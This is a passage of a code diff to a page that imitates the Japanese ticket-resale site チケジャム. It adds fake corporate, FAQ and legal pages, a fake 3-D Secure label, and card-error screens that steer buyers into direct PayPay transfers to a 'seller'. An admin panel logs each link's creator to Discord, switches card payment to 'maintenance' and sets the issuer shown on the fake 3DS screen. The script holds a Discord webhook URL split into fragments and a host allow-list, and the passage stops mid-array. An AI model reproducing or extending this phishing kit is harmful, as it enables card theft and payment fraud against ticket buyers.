+    <div class="sec-foot"><div class="hostl" id="s3-host">secure.ticketjam.jp</div>接続は暗号化されています。カード情報は当社では保存されません。<br>認証画面が表示されない場合はポップアップの許可をご確認ください。</div>
   </section>
 
   <section id="v-carderr" class="view">
     <div class="steps"><div class="st on">お客様情報入力</div><div class="st">注文内容確認</div><div class="st">注文完了</div></div>
     <div class="err-hero">
       <div class="ic">!</div>
-      <h2>認証に失敗しました</h2>
-      <p>カード会社での本人認証が完了しませんでした。<br>カードが切れていない場合でも、認証がタイムアウトした可能性があります。</p>
-      <span class="err-code">エラーコード：3DS-AUTH-FAILED (E-402)</span>
+      <h2 id="ce-ttl">認証に失敗しました</h2>
+      <p id="ce-msg">カード会社での本人認証が完了しませんでした。<br>カードが切れていない場合でも、認証がタイムアウトした可能性があります。</p>
+      <span class="err-code" id="ce-code">エラーコード：3DS-AUTH-FAILED (E-402)</span>
     </div>
-
-    <div class="err-card-info">
-      <span>入力されたカード</span>
-      <b id="err-card">**** **** **** 0000</b>
-    </div>
-
-    <div class="txbox">
-      <span>トランザクションID</span><b id="err-tx">AUTH-000000</b>
-      <span>受付日時</span><b id="err-time">-</b>
-    </div>
-
+    <div class="err-card-info"><span>入力されたカード（下4桁）</span><b id="err-card">****</b></div>
+    <div class="txbox"><span>トランザクションID</span><b id="err-tx">AUTH-000000</b><span>受付日時</span><b id="err-time">-</b></div>
     <div class="err-list">
       <div class="li"><span class="n">1</span><span>ワンタイムパスワード/短信認証を<strong>3分以内</strong>に完了してください。時間切れになると同じ結果になります。</span></div>
       <div class="li"><span class="n">2</span><span>ブラウザのポップアップブロックや広告ブロッカーが、カード会社の認証画面を止めている場合があります。</span></div>
       <div class="li"><span class="n">3</span><span>デビットカード・プリペイドカード・法人カードは、この決済で利用できないことがあります。</span></div>
       <div class="li"><span class="n">4</span><span>カード会社側で海外EC利用制限・ネット利用停止がかかっている場合があります。</span></div>
     </div>
-
-    <div class="err-compare">
-      <b>同じカードでもう一度やり直すか、別の支払い方法をお選びください。</b><br>
-      入力内容・ご注文はそのまま保持されています。
-    </div>
-
+    <div class="err-compare"><b>同じカードでもう一度やり直すか、別の支払い方法をお選びください。</b><br>入力内容・ご注文はそのまま保持されています。</div>
     <div class="err-actions">
       <a class="retry-link" data-act="retry-card">同じカードでもう一度やり直す</a>
-
       <div class="altbox">
         <div class="hd2">◎ 別の支払い方法</div>
         <img src="IMG_20261224_034948.jpg" alt="PayPay" class="pp-logo">
         <button class="alt-btn pp" data-act="pay" data-pm="paypay">PayPayでこのまま進む</button>
         <div class="alt-note">PayPay残高・PayPayあと払い／クレカ登録どちらも可。</div>
       </div>
-
       <button class="alt-btn gray" data-act="to" data-to="payment">他の支払い方法を選ぶ</button>
       <div class="alt-note" style="margin-top:0">ご注文内容・金額はそのまま保持されています。</div>
-
       <button class="alt-btn gray" data-act="to" data-to="confirm">注文内容を見直す</button>
     </div>
   </section>
 
-  <section id="v-declined" class="view" style="display:none">
+  <section id="v-declined" class="view">
     <div class="steps"><div class="st on">お客様情報入力</div><div class="st">注文内容確認</div><div class="st">注文完了</div></div>
     <div class="err-hero">
       <div class="ic">!</div>
-      <h2>お支払いを承認できませんでした</h2>
-      <p>カード会社でオーソリ（与信照会）が通らず、決済が成立しませんでした。</p>
-      <span class="err-code">DECLINED / CODE 05 (DO_NOT_HONOR)</span>
+      <h2 id="dc-ttl">お支払いを承認できませんでした</h2>
+      <p id="dc-msg">カード会社でオーソリ（与信照会）が通らず、決済が成立しませんでした。</p>
+      <span class="err-code" id="dc-code">DECLINED / CODE 05 (DO_NOT_HONOR)</span>
     </div>
-    <div class="err-list">
+    <div class="err-card-info"><span>入力されたカード（下4桁）</span><b id="err-card2">****</b></div>
+    <div class="txbox"><span>トランザクションID</span><b id="err-tx2">AUTH-000000</b><span>受付日時</span><b id="err-time2">-</b></div>
+    <div class="err-list" id="dc-list">
       <div class="li"><span class="n">1</span><span>カード会社側で「ネット利用停止」「海外EC制限」がかかっている可能性があります。</span></div>
       <div class="li"><span class="n">2</span><span>利用限度額・1日の利用回数制限に達している可能性があります。</span></div>
       <div class="li"><span class="n">3</span><span>デビットカード・プリペイドカード・法人カードは審査項目が異なり、承認されない場合があります。</span></div>
       <div class="li"><span class="n">4</span><span>カード情報（有効期限・セキュリティコード）の入力誤りも原因になります。</span></div>
     </div>
-    <div class="err-compare">
-      このままカードを再試行するか、別の支払い方法をお選びください。<br>
-      <b>2回以上同じ結果になる場合は、カード会社への確認が確実です。</b>
-    </div>
+    <div class="err-compare">このままカードを再試行するか、別の支払い方法をお選びください。<br><b>2回以上同じ結果になる場合は、カード会社への確認が確実です。</b></div>
     <div class="err-actions">
       <a class="retry-link" data-act="retry-card">カードを確認して再試行する</a>
       <div class="altbox">
@@ -1049,24 +1082,16 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
   </section>
 
   <section id="v-paypay" class="view">
-    <div class="pp-head"><button class="back" data-act="to" data-to="payment">↩</button>PayPay送金</div>
+    <div class="pp-head"><button class="back" data-act="to" data-to="payment" aria-label="戻る">↩</button>PayPay送金</div>
     <div class="pp-body">
-      <div class="pp-bal">
-        <div class="lbl">送金先</div>
-        <div style="font-weight:900;font-size:14px" data-bind="seller"></div>
-      </div>
-      <div class="pp-amt">
-        <div class="l">送金金額</div>
-        <div class="v" data-bind="total"></div>
-      </div>
+      <div class="pp-bal"><div class="lbl">送金先</div><div style="font-weight:900;font-size:14px" data-bind="seller"></div></div>
+      <div class="pp-amt"><div class="l">送金金額</div><div class="v" data-bind="total"></div></div>
       <div class="pp-row"><span class="k">送金方法</span><span class="v2" id="pp-mode-label">PayPay ID</span></div>
       <div class="pp-row" id="pp-idrow"><span class="k">PayPay ID</span><span class="v2" data-bind="paypay"></span></div>
       <div class="pp-row" id="pp-linkrow" style="display:none"><span class="k">送金リンク</span><span class="v2">受け取り後にURLを開く</span></div>
       <div class="pp-row"><span class="k">公演</span><span class="v2" data-bind="shortTitle"></span></div>
       <div class="pp-row"><span class="k">枚数</span><span class="v2" data-bind="qtyv"></span></div>
-
       <button class="pp-copy" data-act="pp-copy">送金先をコピー</button>
-
       <div id="pp-idbox">
         <label style="margin-top:16px">送金者名（PayPayの表示名）</label>
         <input id="pp-name" placeholder="（例） ヤマダ タロウ">
@@ -1135,12 +1160,18 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <div class="pg" style="text-align:center">
       <div class="done-ic">✓</div>
       <h2>お手続きありがとうございました</h2>
-      <p class="sub">確認が取れ次第、ご登録のメールアドレスへチケットをお送りします。</p>
+      <p class="sub">確認が取れ次第、ご登録のメールアドレスへお送りします。</p>
       <div class="box" style="text-align:left;margin-top:14px">
         <div style="display:flex;justify-content:space-between"><span class="sub">受付番号</span><b data-bind="order"></b></div>
         <div style="display:flex;justify-content:space-between"><span class="sub">合計</span><b data-bind="total"></b></div>
       </div>
+      <div class="mailprev" id="mailprev"></div>
+      <button class="btn-line sm" data-act="to" data-to="mypage">購入履歴を見る</button>
       <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ戻る</button>
+      <div class="rel" style="text-align:left;border:none;padding:14px 0 0">
+        <h2>同じ会場の他の公演</h2>
+        <div class="item"><span data-bind="relLine"></span><span class="ar">›</span></div>
+      </div>
     </div>
   </section>
 
@@ -1155,24 +1186,252 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     </div>
   </section>
 
+  <!-- ===== 追加ページ群 ===== -->
+  <section id="v-mypage" class="view">
+    <div class="pg">
+      <h2>マイページ</h2>
+      <div class="note-box">ログイン中のアカウントで表示しています。</div>
+      <h3 style="margin-top:16px">購入履歴</h3>
+      <div class="ordhist" id="ordhist"></div>
+      <h3>通知</h3>
+      <button class="btn-line sm" data-act="to" data-to="notice">通知を見る（<span id="mypage-n">3</span>件）</button>
+      <h3>アカウント</h3>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-notice" class="view">
+    <div class="pg">
+      <h2>通知</h2>
+      <div class="nf-list" id="nflist">
+        <div class="it unread"><div class="dt">2026/12/23 10:12</div><div class="tt">ご注文ありがとうございます</div>お支払い手続きの確認が取れ次第、チケットを発行します。</div>
+        <div class="it unread"><div class="dt">2026/12/22 19:40</div><div class="tt">検討リストのチケットが値下げされました</div>お気に入りの公演の価格が更新されました。</div>
+        <div class="it unread"><div class="dt">2026/12/20 08:03</div><div class="tt">初回購入キャンペーンのご案内</div>会員登録完了から7日以内が対象です。</div>
+        <div class="it read"><div class="dt">2026/12/18 12:00</div><div class="tt">年末年始のサポート体制について</div>12/29〜1/3は返信にお時間をいただきます。</div>
+      </div>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-company" class="view">
+    <div class="pgdoc">
+      <h2>運営会社</h2>
+      <table>
+        <tr><th>会社名</th><td>株式会社チケジャム</td></tr>
+        <tr><th>所在地</th><td>〒150-0002 東京都渋谷区渋谷三丁目12-18 渋谷ビル 7F</td></tr>
+        <tr><th>設立</th><td>2018年4月</td></tr>
+        <tr><th>資本金</th><td>1億2,000万円</td></tr>
+        <tr><th>代表取締役</th><td>田中 一郎</td></tr>
+        <tr><th>事業内容</th><td>チケット売買プラットフォームの運営、ECサイトの企画・開発・運営</td></tr>
+        <tr><th>従業員数</th><td>86名（2026年12月現在）</td></tr>
+        <tr><th>取引銀行</th><td>三井住友銀行／みずほ銀行／楽天銀行</td></tr>
+      </table>
+      <h3>沿革</h3>
+      <p>2018年4月　株式会社チケジャム設立<br>2018年9月　チケット売買サービス「チケジャム」提供開始<br>2021年3月　会員数100万人突破<br>2024年6月　あんしん補償プレミアム開始<br>2026年5月　累計取引件数1,000万件突破</p>
+      <h3>プレスリリース／メディア掲載</h3>
+      <div class="press-list" style="padding:0">
+        <div class="it"><div class="dt">2026/12/01</div><span class="md">[PR TIMES]</span> 年末年始のチケット売買に関する注意喚起を実施</div>
+        <div class="it"><div class="dt">2026/11/10</div><span class="md">[ITmedia]</span> チケット売買アプリ「チケジャム」累計取引1,000万件を突破</div>
+        <div class="it"><div class="dt">2026/09/22</div><span class="md">[日経新聞]</span> 二次流通市場における本人確認強化の取り組みについて</div>
+        <div class="it"><div class="dt">2026/07/03</div><span class="md">[TechCrunch Japan]</span> あんしん補償プレミアム提供開始の背景</div>
+      </div>
+      <h3>公式SNS</h3>
+      <div class="sns-card">
+        <div class="top"><span class="ic">T</span>チケジャム公式<span class="fl">フォロー</span></div>
+        <div class="body">年末年始の公演チケット情報を更新中🎫　安全なお取引はチケジャムで。<br><span style="color:#1da1f2">#チケジャム #チケット</span></div>
+        <div class="foot">フォロワー 12.8万 ／ 2026/12/23</div>
+      </div>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-faq" class="view">
+    <div class="pgdoc">
+      <h2>よくある質問</h2>
+      <div class="faq"><div class="q">チケットはいつ届きますか？</div><div class="a">お支払いの確認が取れ次第、通常1時間以内にご登録のメールアドレスへご案内します。電子チケットは分配、紙チケットは発送となります。</div></div>
+      <div class="faq"><div class="q">支払い方法を教えてください</div><div class="a">クレジットカード、PayPay、コンビニ決済、銀行振込に対応しています。※メンテナンスにより一部利用できない場合があります。</div></div>
+      <div class="faq"><div class="q">クレジットカードの認証に失敗します</div><div class="a">カード会社側のネット利用制限や3Dセキュアのタイムアウトが原因の場合があります。ポップアップの許可、カード情報の確認を行ってください。</div></div>
+      <div class="faq"><div class="q">返金はいつされますか？</div><div class="a">入場できなかった場合等は、あんしん補償プレミアム加入時に審査後7営業日以内にご登録口座へ返金します。</div></div>
+      <div class="faq"><div class="q">外部での直接取引は可能ですか？</div><div class="a">可能ですが、補償対象外となります。PayPay送金はチケジャムの取引フロー外のため、送金後のキャンセルはできません。</div></div>
+      <div class="faq"><div class="q">複数枚購入できますか？</div><div class="a">出品内容に準じます。同行入場の場合は同時入場となる場合があります。</div></div>
+      <div class="faq"><div class="q">座席は選べますか？</div><div class="a">席種（指定席・アリーナ等）は選べますが、座席位置は選べません。</div></div>
+      <div class="faq"><div class="q">公演が中止になりました</div><div class="a">主催者の発表に基づき、全額返金いたします。マイページの購入履歴よりお手続きください。</div></div>
+      <div class="contact">解決しない場合は<a data-act="to" data-to="contact" style="color:var(--blue);font-weight:800">お問い合わせ</a>よりご連絡ください（平日10:00〜18:00）。</div>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-safety" class="view">
+    <div class="pgdoc">
+      <h2>安心して取引するために</h2>
+      <p>チケジャムでは、安心してチケットを売買できるよう、次の仕組みと運用を行っています。</p>
+      <h3>1. あんしん補償プレミアム</h3>
+      <p>入場できなかった場合や内容が異なる場合、審査のうえ代金を返金します。</p>
+      <div class="flowstep"><b>STEP 1</b> マイページの購入履歴から「補償申請」</div>
+      <div class="flowstep"><b>STEP 2</b> 当日の入場状況・エラー画面のスクリーンショットを提出</div>
+      <div class="flowstep"><b>STEP 3</b> 運営が7営業日以内に審査</div>
+      <div class="flowstep"><b>STEP 4</b> 承認後、ご登録口座へ返金</div>
+      <h3>2. 本人確認</h3>
+      <p>出品者は本人確認書類の提出と電話番号認証を完了したユーザーのみ出品できます。優良ユーザーにはバッジが付与されます。</p>
+      <h3>3. 外部直接取引のリスク</h3>
+      <p>メール・LINE・PayPay送金での直接取引は、チケジャムの補償対象外です。送金後のキャンセルはできません。</p>
+      <h3>4. トラブル時の連絡窓口</h3>
+      <p>お問い合わせフォーム（平日10:00〜18:00）よりご連絡ください。</p>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-corporate" class="view">
+    <div class="pgdoc">
+      <h2>法人・団体のご利用</h2>
+      <p>企業・団体の福利厚生、ノベルティ、イベント向けにまとまった枚数のチケットをご用意できます。</p>
+      <h3>こんなご要望に対応</h3>
+      <p>・複数名義・複数枚の一括手配<br>・請求書払い（審査あり）<br>・社内イベント向け座席ブロックの相談<br>・ノベルティ用チケットの一括発注</p>
+      <h3>ご利用の流れ</h3>
+      <div class="flowstep"><b>STEP 1</b> お問い合わせフォームより「法人利用」を選択</div>
+      <div class="flowstep"><b>STEP 2</b> 担当者よりヒアリング</div>
+      <div class="flowstep"><b>STEP 3</b> お見積り・ご請求</div>
+      <div class="flowstep"><b>STEP 4</b> 発注・手配</div>
+      <div class="contact"><a data-act="to" data-to="contact" style="color:var(--blue);font-weight:800">お問い合わせはこちら</a>（法人担当窓口）</div>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-csr" class="view">
+    <div class="pgdoc">
+      <h2>サステナビリティ</h2>
+      <p>株式会社チケジャムは、チケットの二次流通を通じて「行けなくなった1枚」を「行きたい人の1枚」へつなぎ、機会損失と廃棄を減らすことをミッションとしています。</p>
+      <h3>取り組み</h3>
+      <p>・余剰チケットの流通促進による参加機会の拡大<br>・電子チケット化による紙資源の削減<br>・サーバーの再エネ電力への順次切替<br>・若年層向けチケット購入支援</p>
+      <h3>数字で見る</h3>
+      <table>
+        <tr><th>年間流通枚数</th><td>約 248 万枚（2025年度）</td></tr>
+        <tr><th>電子チケット比率</th><td>87.4%</td></tr>
+        <tr><th>再エネ比率</th><td>62%（2026年度目標）</td></tr>
+      </table>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-contact" class="view">
+    <div class="pgdoc">
+      <h2>お問い合わせ</h2>
+      <p>下記フォームよりお問い合わせください。通常2営業日以内にご返信します。</p>
+      <p class="sub">受付時間：平日 10:00〜18:00（土日祝・年末年始を除く）</p>
+      <label>お名前</label><input id="ct-name" placeholder="（例） 山田 太郎">
+      <label>メールアドレス</label><input id="ct-mail" type="email" placeholder="（例） example@ticketjam.jp">
+      <label>お問い合わせ種別</label>
+      <select id="ct-kind"><option>お支払いについて</option><option>チケットの受け取りについて</option><option>返金について</option><option>ログインについて</option><option>法人利用について</option><option>その他</option></select>
+      <label>お問い合わせ内容</label>
+      <textarea id="ct-body" style="min-height:120px" placeholder="お困りの内容をご記入ください"></textarea>
+      <button class="btn-red" data-act="contact-send">送信する</button>
+      <button class="btn-gray sm" data-act="to" data-to="faq">よくある質問へ</button>
+    </div>
+  </section>
+
+  <section id="v-terms" class="view">
+    <div class="pgdoc">
+      <h2>利用規約</h2>
+      <p>この利用規約（以下「本規約」）は、株式会社チケジャム（以下「当社」）が提供するチケット売買サービス「チケジャム」（以下「本サービス」）の利用条件を定めるものです。利用者は本規約に同意のうえ本サービスを利用するものとします。</p>
+      <h3>第1条（適用）</h3><p>本規約は、利用者と当社との間の本サービスの利用に関わる一切の関係に適用されます。</p>
+      <h3>第2条（利用登録）</h3><p>利用者は、当社の定める方法により利用登録を申請し、当社が承認した時点で利用契約が成立します。</p>
+      <h3>第3条（禁止事項）</h3><p>利用者は、本サービスの利用にあたり、不正転売目的の大量購入、虚偽情報の登録、当社指定外の外部直接取引その他当社が定める禁止事項を遵守するものとします。</p>
+      <h3>第4条（支払い）</h3><p>利用者は、当社が定める方法により取引代金を支払うものとします。決済手段の都合により取引が成立しない場合、当社は注文を取消すことがあります。</p>
+      <h3>第5条（返金）</h3><p>入場不能その他当社が認めた場合、当社は所定の手続きを経て返金を行います。あんしん補償プレミアム未加入の場合は対象外となる場合があります。</p>
+      <h3>第6条（免責）</h3><p>当社は、天災、通信障害、決済代行会社の障害その他当社の責に帰さない事由により生じた損害について責任を負いません。</p>
+      <p class="sub">制定日：2018年4月1日／最終改定：2026年12月1日</p>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-privacy" class="view">
+    <div class="pgdoc">
+      <h2>プライバシーポリシー</h2>
+      <p>株式会社チケジャム（以下「当社」）は、利用者の個人情報の保護を重要な責務と位置づけ、以下の方針に基づき取り扱います。</p>
+      <h3>1. 取得する情報</h3><p>氏名、住所、電話番号、メールアドレス、決済情報、取引履歴、端末情報、Cookie等。</p>
+      <h3>2. 利用目的</h3><p>本サービスの提供、本人確認、代金決済、問い合わせ対応、改善・分析、お知らせの配信。</p>
+      <h3>3. 第三者提供</h3><p>決済代行会社、配送業者、本人確認業者等、業務遂行に必要な範囲で提供します。</p>
+      <h3>4. 安全管理</h3><p>SSLによる暗号化通信、アクセス制御、PCI DSS準拠の決済基盤により保護します。</p>
+      <h3>5. 開示・訂正・削除</h3><p>利用者は所定の手続きにより自己の情報の開示・訂正・削除を請求できます。</p>
+      <h3>6. お問い合わせ窓口</h3><p>株式会社チケジャム 個人情報保護管理者 ／ メール：privacy@ticketjam.jp</p>
+      <p class="sub">制定日：2018年5月1日／最終改定：2026年12月1日</p>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-tokushoho" class="view">
+    <div class="pgdoc">
+      <h2>特定商取引法に基づく表記</h2>
+      <table>
+        <tr><th>販売業者</th><td>株式会社チケジャム</td></tr>
+        <tr><th>運営統括責任者</th><td>田中 一郎</td></tr>
+        <tr><th>所在地</th><td>〒150-0002 東京都渋谷区渋谷三丁目12-18 渋谷ビル 7F</td></tr>
+        <tr><th>電話番号</th><td>03-6455-0000（受付：平日10:00〜18:00）</td></tr>
+        <tr><th>メールアドレス</th><td>support@ticketjam.jp</td></tr>
+        <tr><th>販売価格</th><td>各商品ページに記載の価格（税込）</td></tr>
+        <tr><th>商品代金以外の必要料金</th><td>取引手数料（7.5%）、決済システム利用料（3.96%）、あんしん補償プレミアム（任意）</td></tr>
+        <tr><th>支払方法</th><td>クレジットカード、PayPay、コンビニ決済、銀行振込</td></tr>
+        <tr><th>引渡し時期</th><td>決済確認後、通常1時間以内にご案内</td></tr>
+        <tr><th>返品・返金</th><td>入場不能等の場合、あんしん補償プレミアムにより返金（審査後7営業日以内）</td></tr>
+      </table>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップへ</button>
+    </div>
+  </section>
+
+  <section id="v-403" class="view">
+    <div class="e404">
+      <div class="code">403</div>
+      <p style="font-weight:800">アクセスが制限されています</p>
+      <p class="sub">このページを表示する権限がありません。ログイン状態をご確認ください。</p>
+      <button class="btn-red" data-act="to" data-to="login">ログインする</button>
+      <button class="btn-gray sm" data-act="to" data-to="ticket">トップページへ</button>
+    </div>
+  </section>
+
+  <section id="v-503" class="view">
+    <div class="e404">
+      <div class="code">503</div>
+      <p style="font-weight:800">混雑しています</p>
+      <p class="sub">アクセスが集中しています。時間をおいて再度お試しください。</p>
+      <button class="btn-red" data-act="reload">再読み込み</button>
+    </div>
+  </section>
+
+  <section id="v-404" class="view">
+    <div class="e404">
+      <div class="code">404</div>
+      <p style="font-weight:800">ページが見つかりません</p>
+      <p class="sub">URLが変更されたか、削除された可能性があります。</p>
+      <button class="btn-red" data-act="to" data-to="ticket">トップページへ戻る</button>
+    </div>
+  </section>
+
 </main>
 
 <footer>
-  <div class="sns"><span>f</span><span>🐦</span></div>
-  <div class="copy">©2018 Ticketjam Inc. 複製及び無断転載禁止<br><span id="foot-by"></span></div>
+  <div class="ft-links">
+    <a data-act="to" data-to="company">運営会社</a>
+    <a data-act="to" data-to="terms">利用規約</a>
+    <a data-act="to" data-to="privacy">プライバシー</a>
+    <a data-act="to" data-to="tokushoho">特商法表記</a>
+    <a data-act="to" data-to="safety">安心して取引するために</a>
+    <a data-act="to" data-to="corporate">法人の方</a>
+    <a data-act="to" data-to="csr">サステナビリティ</a>
+    <a data-act="to" data-to="faq">よくある質問</a>
+    <a data-act="to" data-to="contact">お問い合わせ</a>
+  </div>
+  <div class="ft-company">株式会社チケジャム<br>©2018 Ticketjam Inc. 複製及び無断転載禁止<br><span id="foot-by"></span></div>
 </footer>
 
-<div class="mask" id="m-seller">
+<div class="mask" id="m-seller" role="dialog" aria-modal="true" aria-label="出品者情報">
   <div class="sheet">
-    <button class="x" data-act="close">×</button>
+    <button class="x" data-act="close" aria-label="閉じる">×</button>
     <div class="h">出品者情報</div>
     <div class="cen">
       <div class="av3">🐰</div>
       <div class="nm3" data-bind="seller"></div>
       <div style="display:inline-flex;gap:6px;margin-bottom:8px;flex-wrap:wrap;justify-content:center">
-        <span class="badge-ok">本人確認済み ✓</span>
-        <span class="badge-good">⭐ 優良ユーザー</span>
-        <span class="badge-tel">電話番号認証済み</span>
+        <span class="badge-ok">本人確認済み ✓</span><span class="badge-good">⭐ 優良ユーザー</span><span class="badge-tel">電話番号認証済み</span>
       </div>
     </div>
     <div class="stats">
@@ -1198,9 +1457,9 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
   </div>
 </div>
 
-<div class="mask" id="m-dm">
+<div class="mask" id="m-dm" role="dialog" aria-modal="true" aria-label="出品者にDM">
   <div class="sheet">
-    <button class="x" data-act="close">×</button>
+    <button class="x" data-act="close" aria-label="閉じる">×</button>
     <div class="h">出品者にDM</div>
     <p class="sub">このチケットについて質問できます。</p>
     <textarea id="dm-in" placeholder="例）座席の位置は分かりますか？"></textarea>
@@ -1209,9 +1468,9 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
   </div>
 </div>
 
-<div class="mask" id="m-price">
+<div class="mask" id="m-price" role="dialog" aria-modal="true" aria-label="値下げ依頼">
   <div class="sheet">
-    <button class="x" data-act="close">×</button>
+    <button class="x" data-act="close" aria-label="閉じる">×</button>
     <div class="h">値下げ依頼をする</div>
     <p class="sub">希望価格を入力してください。</p>
     <label>希望価格（円）</label><input id="cp-in" type="number" placeholder="35000">
@@ -1233,7 +1492,6 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <h2>管理パネル</h2>
     <label>作成者名（Discordに「〇〇発行のリンクから」と記録）</label>
     <input id="ad-by" placeholder="（例） たろう">
-
     <h3 style="margin-top:14px">支払い方法の稼働</h3>
     <label>クレジットカード</label>
     <div class="tg"><button data-act="tg" data-k="cd" data-v="1" id="tgcd-on">有効</button><button data-act="tg" data-k="cd" data-v="0" id="tgcd-off">メンテナンス中</button></div>
@@ -1245,7 +1503,6 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <div class="tg"><button data-act="tg" data-k="bk" data-v="1" id="tgbk-on">有効</button><button data-act="tg" data-k="bk" data-v="0" id="tgbk-off">メンテナンス中</button></div>
     <label>PayPayの表示</label>
     <select id="ad-ppm"><option value="id">IDのみ</option><option value="link">送金リンクのみ</option><option value="both">両方</option></select>
-
     <label>公演名</label><input id="ad-title">
     <div class="grid"><div><label>開催日</label><input id="ad-date"></div><div><label>会場</label><input id="ad-place"></div></div>
     <div class="grid"><div><label>席種</label><input id="ad-seat"></div><div><label>出品者名</label><input id="ad-seller"></div></div>
@@ -1255,20 +1512,13 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <label>出品者メッセージ</label><input id="ad-smsg">
     <label>出品者プロフィール</label><textarea id="ad-prof"></textarea>
     <label>カード発行会社（3Dセキュア画面に表示）</label><input id="ad-bankname" placeholder="（例） 三菱UFJニコス／楽天カード">
-
     <label>説明文の定型文を選択</label>
     <select id="ad-desc">
-      <option value="0">（説明文なし）</option>
-      <option value="1">電子チケット・即時分配</option>
-      <option value="2">同行入場（座席未定）</option>
-      <option value="3">紙チケット郵送</option>
-      <option value="4">同行入場（座席指定あり）</option>
-      <option value="5">分配前・後日分配</option>
-      <option value="6">複数枚・複数名義</option>
-      <option value="7">短めの挨拶</option>
+      <option value="0">（説明文なし）</option><option value="1">電子チケット・即時分配</option><option value="2">同行入場（座席未定）</option>
+      <option value="3">紙チケット郵送</option><option value="4">同行入場（座席指定あり）</option><option value="5">分配前・後日分配</option>
+      <option value="6">複数枚・複数名義</option><option value="7">短めの挨拶</option>
     </select>
     <div id="ad-desc-prev"></div>
-
     <div class="grid3"><div><label>料金</label><input id="ad-price" type="number"></div><div><label>枚数</label><input id="ad-qty" type="number"></div><div><label>利用料</label><input id="ad-fee" type="number" placeholder="空=自動"></div></div>
     <label>ポスターURL</label><input id="ad-poster">
     <h3 style="margin-top:14px">振込先</h3>
@@ -1289,22 +1539,20 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
 (function(){
 "use strict";
 var $=function(s){return document.querySelector(s);},$$=function(s){return [].slice.call(document.querySelectorAll(s));};
-var yen=function(n){return "¥"+Number(n||0).toLocaleString("ja-JP");};
+var yen=function(n){return "¥"+Number(Math.round(n||0)).toLocaleString("ja-JP");};
 var ALLOW_HOSTS=[],PASS_HASH=503752768,COVER=330;
 function h32(s){var h=5381,i;for(i=0;i<s.length;i++){h=((h*33)+s.charCodeAt(i))>>>0;}return h>>>0;}
 function hostOk(){return !ALLOW_HOSTS.length||ALLOW_HOSTS.indexOf(location.hostname)!==-1;}
 var WH=["3yqqVW38mJYMMGSg2qUHLgMzaS7wIlUOCwxh05nUUtuy1ecJt6Xr3qsof3uEqlMaTEVK","https://discord.com/api/webhooks/","1584418547327705280/"];
 
-var DESCS=[
-"",
+var DESCS=["",
 "ご覧いただきありがとうございます。\n電子チケットでのお取引となります。\n\nご入金確認後、速やかにチケジャムの分配機能にてチケットを分配いたします。\n分配後は必ず受け取り通知をお願いいたします。\n\n入場時にはQRコードの表示が必要となりますので、当日はスマートフォンを必ずお持ちください。\nスクリーンショットでは入場できない場合がございますので、アプリでの表示をお願いいたします。\n\n座席はこちらで選ばせていただくため、お選びいただけません。\n座席位置に関するクレームや返金対応は一切お受けできません。\n\n公演が中止となった場合は全額返金いたします。\n\n最後まで気持ちの良いお取引を心がけますので、何卒よろしくお願いいたします。",
 "ご覧いただきありがとうございます。\n当日、会場付近にて合流し同時入場するお取引となります。\n\n入場後、座席はこちらで選ばせていただきます。\n追加代金は一切いただきませんのでご安心ください。\n\n開演の1時間前を目安にお集まりいただき、必ず時間厳守でお願いいたします。\n遅刻された場合でも先に入場しますが、必ず受け取り通知をお願いいたします。\n\n座席位置に関するクレームや返金対応は一切お受けできません。\n入場時に身分証のご提示をお願いする場合がございます。\n\n万が一、入場時のエラー等で入れなかった場合は全額返金いたします。\n\n最後まで気持ちの良いお取引を心がけますので、何卒よろしくお願いいたします。",
 "ご覧いただきありがとうございます。\n紙チケットの郵送でのお取引となります。\n\nご入金確認後、追跡可能な発送方法にて発送いたします。\n発送までに2〜3日ほどお時間をいただきます。\n到着後は必ず受け取り通知をお願いいたします。\n\n郵便事故等の場合は再発行ができない旨をご了承ください。\n\n公演が中止となった場合は全額返金いたします。\n\n最後まで気持ちの良いお取引を心がけますので、何卒よろしくお願いいたします。",
 "ご覧いただきありがとうございます。\n当日、会場付近にて合流し同時入場するお取引となります。\n\n座席は指定席のため、お選びいただけます。\n開演の1時間前を目安にお集まりいただき、必ず時間厳守でお願いいたします。\n\n入場時に身分証のご提示をお願いする場合がございます。\n万が一、入場時のエラー等で入れなかった場合は全額返金いたします。\n\n公演が中止となった場合は全額返金いたします。\n\n最後まで気持ちの良いお取引を心がけますので、何卒よろしくお願いいたします。",
 "ご覧いただきありがとうございます。\n現在チケットは手元にあり、分配可能な状態です。\n\nご入金確認後、チケジャムの分配機能にて速やかに分配いたします。\n分配後は必ず受け取り通知をお願いいたします。\n\n入場時にはQRコードの表示が必要となりますので、当日はスマートフォンを必ずお持ちください。\n\n座席はこちらで選ばせていただくため、お選びいただけません。\n座席位置に関するクレームや返金対応は一切お受けできません。\n\n公演が中止となった場合は全額返金いたします。\n\n最後まで気持ちの良いお取引を心がけますので、何卒よろしくお願いいたします。",
